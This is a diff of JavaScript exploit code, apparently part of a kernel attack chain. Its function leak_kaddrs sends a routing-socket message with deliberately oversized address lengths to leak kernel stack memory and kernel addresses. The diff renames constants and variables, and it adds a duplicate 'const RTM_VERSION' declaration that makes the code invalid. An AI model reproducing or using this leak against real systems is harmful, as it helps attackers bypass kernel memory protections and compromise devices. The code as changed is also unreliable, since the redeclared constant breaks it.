@@ -1,8 +1,11 @@
 //#region Contants
 const RTM_GET = 4;
+const RTM_VERSION = 5;
 const RTA_DST = 1;
 const RTM_VERSION = 5;
 const RTA_AUTHOR = 0x40;
+const STACK_LEN = 0x58;
+const LEAK_LEN = 0xff;
 const DST_LEN = 0x58;
 const AUTHOR_LEN = 0xff;
 
@@ -343,18 +346,18 @@ function leak_kaddrs() {
   msg.rtm.rtm_addrs = RTA_DST | RTA_AUTHOR;
   msg.rtm.rtm_seq = 0x1234;
 
-  const dst_addr = sockaddr_in.new(msg.addr.add(msg.rtm.rtm_msglen));
-  dst_addr.sin_len = DST_LEN;
-  dst_addr.sin_family = AF_INET;
-  dst_addr.sin_addr = 0x0100007f; // 127.0.0.1
+  const gateway_addr = sockaddr_in.new(msg.addr.add(msg.rtm.rtm_msglen));
+  gateway_addr.sin_len = STACK_LEN;
+  gateway_addr.sin_family = AF_INET;
+  gateway_addr.sin_addr = 0x0100007f; // 127.0.0.1
 
-  msg.rtm.rtm_msglen += DST_LEN;
+  msg.rtm.rtm_msglen += STACK_LEN;
 
   const author_addr = sockaddr_in.new(msg.addr.add(msg.rtm.rtm_msglen));
-  author_addr.sin_len = AUTHOR_LEN;
+  author_addr.sin_len = LEAK_LEN;
   author_addr.sin_family = AF_INET6;
 
-  msg.rtm.rtm_msglen += AUTHOR_LEN;
+  msg.rtm.rtm_msglen += LEAK_LEN;
 
   const omsglen = msg.rtm.rtm_msglen;
 
@@ -375,7 +378,7 @@ function leak_kaddrs() {
     throw new Error('Unable to leak kernel stack !!');
   }
 
-  const offset = msg.rtm.rtm_msglen - rt_msghdr.sizeof - DST_LEN;
+  const offset = msg.rtm.rtm_msglen - rt_msghdr.sizeof - STACK_LEN;
   const size = msg.rtm.rtm_msglen - offset;
 
   const stack = new ArrayBuffer(size);
